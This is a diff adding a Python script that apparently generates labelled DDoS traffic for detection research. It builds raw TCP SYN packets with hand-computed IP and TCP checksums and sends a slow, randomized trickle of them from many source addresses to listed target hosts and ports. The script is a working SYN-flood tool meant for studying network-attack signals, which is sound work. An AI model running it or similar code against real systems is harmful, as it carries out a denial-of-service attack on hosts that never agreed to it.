@@ -1,0 +1,61 @@
+#!/usr/bin/env python3
+"""
+DDoS label. A slow trickle of TCP SYNs from many real source addresses that
+never complete a handshake from the sender's side: raw SYNs with no ACK
+follow up. The aggregate rate is low. The signal is in connection state: a
+high share of SYN packets, few packets that close a connection, and many new
+flows. Needs root (raw socket) and the source addresses configured on the
+host, which the campaign setup does. The host's own stack answers the
+victim's SYN ACK with a reset, which shows as a few teardown packets.
+
+Usage: python3 ./syn_trickle [targets_file] [source_ips_file] [duration_s] [syns_per_second]
+"""
+import random
+import socket
+import struct
+import sys
+import time
+
+TARGETS_FILE = sys.argv[1] if len(sys.argv) > 1 else "/tmp/targets.txt"
+SOURCES_FILE = sys.argv[2] if len(sys.argv) > 2 else "/tmp/fc_source_ips.txt"
+DURATION = float(sys.argv[3]) if len(sys.argv) > 3 else 300.0
+RATE = float(sys.argv[4]) if len(sys.argv) > 4 else 40.0
+
+with open(TARGETS_FILE) as f:
+    TARGETS = [line.strip() for line in f if line.strip()]
+with open(SOURCES_FILE) as f:
+    SOURCES = [line.strip() for line in f if line.strip()]
+
+
+def checksum(data):
+    if len(data) % 2:
+        data += b"\0"
+    total = sum(struct.unpack("!%dH" % (len(data) // 2), data))
+    total = (total >> 16) + (total & 0xFFFF)
+    total += total >> 16
+    return ~total & 0xFFFF
+
+
+def syn_packet(src, dst, sport, dport):
+    s, d = socket.inet_aton(src), socket.inet_aton(dst)
+    tcp = struct.pack("!HHLLBBHHH", sport, dport, random.getrandbits(32), 0, 5 << 4, 0x02, 29200, 0, 0)
+    pseudo = s + d + struct.pack("!BBH", 0, socket.IPPROTO_TCP, len(tcp))
+    tcp = tcp[:16] + struct.pack("!H", checksum(pseudo + tcp)) + tcp[18:]
+    ip = struct.pack("!BBHHHBBH4s4s", 0x45, 0, 20 + len(tcp), random.getrandbits(16), 0, 64,
+                     socket.IPPROTO_TCP, 0, s, d)
+    return ip[:10] + struct.pack("!H", checksum(ip)) + ip[12:] + tcp
+
+
+raw = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_RAW)
+end = time.time() + DURATION
+sent = 0
+while time.time() < end:
+    dst, dport = random.choice(TARGETS).rsplit(":", 1)
+    pkt = syn_packet(random.choice(SOURCES), dst, random.randint(1024, 65535), int(dport))
+    try:
+        raw.sendto(pkt, (dst, 0))
+        sent += 1
+    except OSError:
+        pass
+    time.sleep(random.expovariate(RATE))
+print(f"Sent {sent} SYNs.")
